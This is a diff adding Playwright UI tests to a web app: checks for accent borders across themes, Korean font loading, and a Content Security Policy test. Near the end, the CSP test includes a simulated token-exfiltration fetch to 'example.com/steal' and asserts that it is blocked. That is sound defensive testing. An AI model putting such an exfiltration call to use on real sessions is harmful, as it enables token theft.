@@ -72,3 +72,98 @@ test('simple view at 390px: no horizontal overflow on key screens', async ({ bro
   }
   await ctx.close();
 });
+
+/** Q15 runtime check: no element in the page body has a one-sided accent border (computed style). */
+async function oneSidedBorders(page: Page): Promise<string[]> {
+  return page.evaluate(() => {
+    const bad: string[] = [];
+    for (const el of Array.from(document.querySelectorAll('main *, [role="dialog"] *'))) {
+      const h = el as HTMLElement;
+      if (h.closest('[role="tablist"], table, thead, tbody, tr, nav')) continue; // structural lines (allowed)
+      const cs = getComputedStyle(h);
+      const w = [cs.borderTopWidth, cs.borderRightWidth, cs.borderBottomWidth, cs.borderLeftWidth].map(parseFloat);
+      const c = [cs.borderTopColor, cs.borderRightColor, cs.borderBottomColor, cs.borderLeftColor];
+      const s = [cs.borderTopStyle, cs.borderRightStyle, cs.borderBottomStyle, cs.borderLeftStyle];
+      const visible = w.map((x, i) => x > 0 && s[i] !== 'none');
+      const n = visible.filter(Boolean).length;
+      if (n === 0) continue;
+      const maxW = Math.max(...w);
+      const unequalWidth = n === 4 && new Set(w).size > 1;
+      const oneSideThick = n < 4 && maxW >= 2;
+      const colorAccent = n === 4 && new Set(c).size > 1;
+      if (unequalWidth || oneSideThick || colorAccent) bad.push(`${h.tagName.toLowerCase()}.${String(h.className).slice(0, 60)}`);
+    }
+    return bad.slice(0, 10);
+  });
+}
+
+test('Q15: no one-sided accent borders on dashboards, portal and AI panel — themes t1/t4/t7, both views', async ({ page }) => {
+  await freshStart(page);
+  for (const theme of ['t1', 't4', 't7']) {
+    for (const view of ['standard', 'simple']) {
+      await page.goto('/');
+      await page.evaluate(([t, v]) => localStorage.setItem('gmx:prefs:v1', JSON.stringify({ theme: t, view: v })), [theme, view]);
+      for (const r of ['/sme/ax', '/gm/ax', '/sme/portal', '/gm/portal/products']) {
+        await page.goto(r);
+        await page.waitForTimeout(250);
+        expect(await oneSidedBorders(page), `${r} ${theme} ${view}`).toEqual([]);
+      }
+    }
+  }
+  await page.goto('/sme/ax');
+  await page.getByTestId('ai-dashboard').click();
+  await expect(page.getByTestId('ai-headline')).toBeVisible();
+  expect(await oneSidedBorders(page), 'AI panel').toEqual([]);
+});
+
+test('Q13: Noto Sans KR is really loaded for Korean glyphs in every used weight; forms and SVG inherit it', async ({ page }) => {
+  await freshStart(page);
+  await page.goto('/sme/ax/requests');
+  const r = await page.evaluate(async () => {
+    await document.fonts.ready;
+    const weights = [400, 500, 600, 700, 800];
+    await Promise.all(weights.map((w) => document.fonts.load(`${w} 16px "Noto Sans KR"`, '가나다ABC123')));
+    const loaded = weights.map((w) => document.fonts.check(`${w} 16px "Noto Sans KR"`, '가'));
+    const family = (el: Element | null) => (el ? getComputedStyle(el).fontFamily : '');
+    const faces = Array.from(document.fonts).filter((f) => f.family.replace(/["']/g, '') === 'Noto Sans KR' && f.status === 'loaded').map((f) => f.weight);
+    return {
+      loaded,
+      faces: [...new Set(faces)].sort(),
+      body: family(document.body),
+      input: family(document.querySelector('input')),
+      button: family(document.querySelector('button')),
+      synthesis: getComputedStyle(document.documentElement).fontSynthesis,
+    };
+  });
+  expect(r.loaded.every(Boolean)).toBe(true);
+  expect(r.body.startsWith('"Noto Sans KR"')).toBe(true);
+  expect(r.input.startsWith('"Noto Sans KR"')).toBe(true);
+  expect(r.button.startsWith('"Noto Sans KR"')).toBe(true);
+  expect(r.synthesis).toBe('none');
+  for (const w of ['400', '500', '600', '700', '800']) expect(r.faces).toContain(w);
+});
+
+test('CSP: pages run without violations and the browser cannot send data to foreign hosts', async ({ page }) => {
+  const violations: string[] = [];
+  page.on('console', (m) => { if (/Content Security Policy|Refused to/i.test(m.text())) violations.push(m.text()); });
+  await freshStart(page);
+  for (const r of ['/', '/sme/ax', '/gm/ax/formulation', '/sme/portal', '/gm/portal/products', '/sme/ax?frame=mobile']) {
+    await page.goto(r);
+    await page.waitForTimeout(300);
+  }
+  await page.goto('/sme/ax');
+  await page.getByTestId('device-switch').getByText('PC+Mobile').click(); // same-origin 390px iframe must load under the CSP
+  await expect(page.getByTestId('device-frame')).toBeVisible();
+  await page.waitForTimeout(800);
+  expect(violations).toEqual([]);
+  // an injected script could not exfiltrate the session token: connect-src is self-only
+  const blocked = await page.evaluate(async () => {
+    try {
+      await fetch('https://example.com/steal?t=x', { mode: 'no-cors' });
+      return false;
+    } catch {
+      return true;
+    }
+  });
+  expect(blocked).toBe(true);
+});
